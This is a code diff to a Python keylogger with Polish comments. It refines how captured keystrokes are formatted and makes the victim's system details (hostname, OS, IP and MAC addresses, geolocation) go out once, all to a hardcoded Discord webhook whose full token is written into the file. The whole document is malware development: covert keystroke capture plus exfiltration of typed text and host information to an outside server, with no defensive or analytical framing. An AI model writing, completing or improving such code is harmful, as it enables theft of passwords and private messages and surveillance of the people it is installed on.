@@ -9,7 +9,6 @@ import platform
 import socket
 import geocoder
 import psutil
-import pythoncom
 
 # === Ustawienia ===
 WEBHOOK_URL = "https://discord.com/api/webhooks/1360942792540684438/8GkVbhnI8fPO6c8yeYN59KLuNAvCem_-50Bef334UkPn_gMrYMA0DWd3RxyliUPq6R8L"
@@ -26,6 +25,7 @@ key_log = []
 current_time = None
 backspace_count = 0
 log_lock = threading.Lock()
+system_info_sent = False
 
 def format_key(key):
     global backspace_count
@@ -33,23 +33,25 @@ def format_key(key):
         if key.char == '\b':
             backspace_count += 1
             return ""
+        elif ord(key.char) < 32:
+            return ""
         else:
             backspace_count = 0
-            return f"{key.char} "
+            return key.char
     except AttributeError:
         if key == keyboard.Key.space:
             return " "
         elif key == keyboard.Key.enter:
             return "\n"
         elif key == keyboard.Key.backspace:
-            return "\b"
+            return ""
         elif key == keyboard.Key.tab:
             return "\t"
         else:
             return f"[{key.name}] "
 
 def send_log():
-    global key_log, backspace_count
+    global key_log, backspace_count, system_info_sent
     while True:
         time.sleep(SEND_INTERVAL)
         with log_lock:
@@ -61,8 +63,8 @@ def send_log():
         try:
             log_content = "".join(str(item) for item in batch)
             if current_backspaces > 0:
-                log_content += f"\n__**[Key.backspace]**__ = {current_backspaces} razy"
-            system_info = get_system_info()
+                log_content += f"\n__**[Key.backspace]**__ (kliknięto {current_backspaces} razy)"
+            system_info = get_system_info() if not system_info_sent else ""
             full_payload_text = f"{system_info}\n\n{log_content}"
             chunks = [
                 full_payload_text[i:i + MAX_MESSAGE_LENGTH]
@@ -78,6 +80,7 @@ def send_log():
             if all_sent:
                 with log_lock:
                     del key_log[:batch_len]
+                    system_info_sent = True
                     if backspace_count == current_backspaces:
                         backspace_count = 0
         except requests.exceptions.RequestException as e:
@@ -87,14 +90,11 @@ def send_log():
 
 def get_system_info():
     interfaces = psutil.net_if_addrs()
-
     ip_lines = []
     mac_lines = []
     gw_lines = []
     dns_lines = []
-
     af_link = getattr(psutil, "AF_LINK", None)
-
     for interface, addrs in interfaces.items():
         for addr in addrs:
             if addr.family == socket.AF_INET:
@@ -102,13 +102,11 @@ def get_system_info():
                 gw_lines.append(f"Interface: {interface} | Candidate GW/IF IP: {addr.address}")
                 dns_lines.append(f"Interface: {interface} | Candidate DNS/IF IP: {addr.address}")
                 break
-
     for interface, addrs in interfaces.items():
         for addr in addrs:
             if af_link is not None and addr.family == af_link:
                 mac_lines.append(f"Interface: {interface} | MAC: {addr.address}")
                 break
-
     try:
         ip = socket.gethostbyname(socket.gethostname())
         location = geocoder.ip(ip)
@@ -118,14 +116,11 @@ def get_system_info():
             location_info = "Unknown / Local IP"
     except Exception as e:
         location_info = f"Error - {e}"
-
     ip_text = "\n".join(ip_lines) if ip_lines else "Brak"
     mac_text = "\n".join(mac_lines) if mac_lines else "Brak"
     gw_text = "\n".join(gw_lines) if gw_lines else "Brak"
     dns_text = "\n".join(dns_lines) if dns_lines else "Brak"
-
     return (
-        "```text\n"
         "System Information:\n"
         f"- Hostname: {socket.gethostname()}\n"
         f"- OS Version: {platform.platform()}\n"
@@ -136,9 +131,7 @@ def get_system_info():
         f"- MAC:\n{mac_text}\n"
         f"- Gateway info:\n{gw_text}\n"
         f"- DNS info:\n{dns_text}\n"
-        "```"
     )
-    return system_info
 
 def on_press(key):
     with log_lock:
